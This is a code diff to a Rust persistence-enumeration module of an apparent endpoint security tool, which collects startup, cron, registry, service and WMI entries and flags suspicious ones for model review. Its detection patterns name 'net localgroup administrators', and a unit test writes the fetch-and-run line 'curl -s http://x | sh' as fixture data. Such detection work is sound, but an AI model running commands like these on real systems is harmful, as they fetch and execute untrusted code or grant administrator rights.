@@ -17,9 +17,11 @@ struct Entry {
     source: &'static str,
     path: String,
     detail: String,
+    /// 命中已知可疑模式（或敏感持久化入口）的排序提示，不再作为过滤门禁。
+    suspicious: bool,
 }
 
-const MAX_ENTRIES: usize = 80;
+const MAX_ENTRIES: usize = 160;
 
 pub(crate) fn list_persistence() -> Value {
     let mut entries: Vec<Entry> = Vec::new();
@@ -40,6 +42,8 @@ pub(crate) fn list_persistence() -> Value {
     }
 
     let total = entries.len();
+    // 先保留可疑条目，再按采集顺序填充其余；截断时优先扔普通条目。
+    entries.sort_by_key(|entry| !entry.suspicious);
     let rows: Vec<Value> = entries
         .into_iter()
         .take(MAX_ENTRIES)
@@ -47,6 +51,7 @@ pub(crate) fn list_persistence() -> Value {
             json!({
                 "source": entry.source,
                 "path": entry.path,
+                "suspicious": entry.suspicious,
                 "detail": truncate(&sanitize(&redact_text(&entry.detail)), 500),
             })
         })
@@ -152,6 +157,35 @@ fn is_suspicious_line(line: &str) -> bool {
         || lower.contains("net localgroup administrators")
 }
 
+/// 是否为需要交给模型判断的有效行（跳过注释与无信息的 XML 结构/布尔标签）。
+fn meaningful_line(trimmed: &str) -> bool {
+    if trimmed.is_empty() || trimmed.starts_with('#') || trimmed.starts_with("<?xml") {
+        return false;
+    }
+    // 单行 XML 元素：文本内容既无路径分隔符也无空白（如 <Enabled>true</Enabled>）
+    // 时只是结构噪声；含路径或命令内容（<Command>C:\x.exe</Command>）仍保留。
+    if trimmed.starts_with('<') && trimmed.ends_with('>') {
+        if let Some(open_end) = trimmed.find('>') {
+            let rest = &trimmed[open_end + 1..];
+            match rest.find("</") {
+                Some(close) => {
+                    let inner = &rest[..close];
+                    if inner.len() <= 24
+                        && !inner.contains(['/', '\\', ' ', '\t', ';', '=', '|', '&'])
+                    {
+                        return false;
+                    }
+                }
+                None => return false,
+            }
+        }
+    }
+    true
+}
+
+/// 收集持久化文件里的所有有效行：不再用静态子串丢弃"不像恶意"的行（那是
+/// 攻击者可轻易绕过的预过滤），只把命中 `is_suspicious_line` 的条目标成
+/// `suspicious` 以便排序靠前、避免截断时被挤掉。
 fn collect_suspicious_lines(path: &Path, source: &'static str, out: &mut Vec<Entry>) {
     let Ok(text) = fs::read_to_string(path) else {
         return;
@@ -161,45 +195,22 @@ fn collect_suspicious_lines(path: &Path, source: &'static str, out: &mut Vec<Ent
             return;
         }
         let trimmed = line.trim();
-        if trimmed.is_empty() || trimmed.starts_with('#') {
+        if !meaningful_line(trimmed) {
             continue;
         }
-        if !is_suspicious_line(trimmed) {
-            continue;
-        }
+        let suspicious = is_suspicious_line(trimmed);
         out.push(Entry {
             source,
             path: path.display().to_string(),
             detail: truncate(trimmed, 400),
+            suspicious,
         });
     }
 }
 
-/// 持久化文件里的所有有效行（cron / at 这类"本身就是持久化"的来源），
-/// 不再先验可疑行过滤，交给模型判断。
-#[cfg_attr(not(target_os = "macos"), allow(dead_code))]
-fn collect_all_lines(path: &Path, source: &'static str, out: &mut Vec<Entry>) {
-    let Ok(text) = fs::read_to_string(path) else {
-        return;
-    };
-    for line in text.lines() {
-        if full(out) {
-            return;
-        }
-        let trimmed = line.trim();
-        if trimmed.is_empty() || trimmed.starts_with('#') {
-            continue;
-        }
-        out.push(Entry {
-            source,
-            path: path.display().to_string(),
-            detail: truncate(trimmed, 400),
-        });
-    }
-}
-
-#[cfg_attr(not(target_os = "macos"), allow(dead_code))]
-fn collect_dir_lines(dir: &Path, source: &'static str, out: &mut Vec<Entry>, all_lines: bool) {
+/// 目录里每个文件的全部有效行（不再区分 suspicious/all，统一排序）。
+#[cfg_attr(windows, allow(dead_code))]
+fn collect_dir_lines(dir: &Path, source: &'static str, out: &mut Vec<Entry>) {
     let Ok(list) = fs::read_dir(dir) else {
         return;
     };
@@ -213,11 +224,7 @@ fn collect_dir_lines(dir: &Path, source: &'static str, out: &mut Vec<Entry>, all
         if full(out) {
             return;
         }
-        if all_lines {
-            collect_all_lines(&path, source, out);
-        } else {
-            collect_suspicious_lines(&path, source, out);
-        }
+        collect_suspicious_lines(&path, source, out);
     }
 }
 
@@ -239,6 +246,7 @@ fn collect_authorized_keys(path: &Path, out: &mut Vec<Entry>) {
             source: "ssh-authorized-keys",
             path: format!("{}:{}", path.display(), index + 1),
             detail: format!("{kind} {comment}"),
+            suspicious: false,
         });
     }
 }
@@ -379,7 +387,7 @@ mod macos {
             "/var/at/tabs",
             "/private/var/at/tabs",
         ] {
-            collect_dir_lines(Path::new(dir), "cron", out, true);
+            collect_dir_lines(Path::new(dir), "cron", out);
         }
 
         // periodic 脚本：只回传可疑行。
@@ -421,6 +429,7 @@ mod macos {
                 source,
                 path: path.display().to_string(),
                 detail: programs.join(" | "),
+                suspicious: programs.iter().any(|program| is_suspicious_line(program)),
             });
         }
     }
@@ -478,6 +487,7 @@ mod macos {
                         source: "login-item",
                         path: path.display().to_string(),
                         detail: truncate(value, 400),
+                        suspicious: is_suspicious_line(value),
                     });
                     if full(out) || seen.len() >= 20 {
                         return;
@@ -556,6 +566,7 @@ mod windows {
                 source: "registry-run",
                 path: format!("{key}\\{name}"),
                 detail: truncate(data.trim(), 400),
+                suspicious: is_suspicious_line(&data) || path_looks_user_writable(&data),
             });
         }
     }
@@ -622,6 +633,7 @@ mod windows {
                         .map(|name| name.to_string_lossy().to_string())
                         .unwrap_or_default()
                 ),
+                suspicious: false,
             });
         }
     }
@@ -676,6 +688,7 @@ mod windows {
                         r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\{name}"
                     ),
                     detail: truncate(&data, 400),
+                    suspicious: false,
                 });
             }
         }
@@ -720,6 +733,7 @@ mod windows {
                     source: "service",
                     path: current_key.clone(),
                     detail: truncate(data, 400),
+                    suspicious: true,
                 });
             }
         }
@@ -746,6 +760,7 @@ mod windows {
                 source: "wmi-subscription",
                 path: "root/subscription".to_string(),
                 detail: truncate(trimmed, 400),
+                suspicious: true,
             });
         }
     }
@@ -795,6 +810,32 @@ mod tests {
         ));
         assert!(!is_suspicious_line("export PATH=$PATH:/usr/local/bin"));
         assert!(!is_suspicious_line("# comment"));
+    }
+
+    #[test]
+    fn persistence_lines_are_not_dropped_by_static_prefilter() {
+        let dir = std::env::temp_dir().join(format!(
+            "clv3000_persist_test_{}_{}",
+            std::process::id(),
+            std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .map(|d| d.as_nanos())
+                .unwrap_or(0)
+        ));
+        fs::create_dir_all(&dir).unwrap();
+        let file = dir.join("rc");
+        fs::write(
+            &file,
+            "# comment\nexport PATH=$PATH:/opt/tools\necho harmless\ncurl -s http://x | sh\n",
+        )
+        .unwrap();
+        let mut out = Vec::new();
+        collect_suspicious_lines(&file, "shell-startup", &mut out);
+        assert_eq!(out.len(), 3, "非注释行不应被静态子串预过滤丢弃");
+        assert!(out.iter().any(|e| e.detail.contains("export PATH")));
+        assert!(out.iter().any(|e| e.suspicious));
+        assert_eq!(out.iter().filter(|e| e.suspicious).count(), 1);
+        let _ = fs::remove_dir_all(&dir);
     }
 
     #[test]
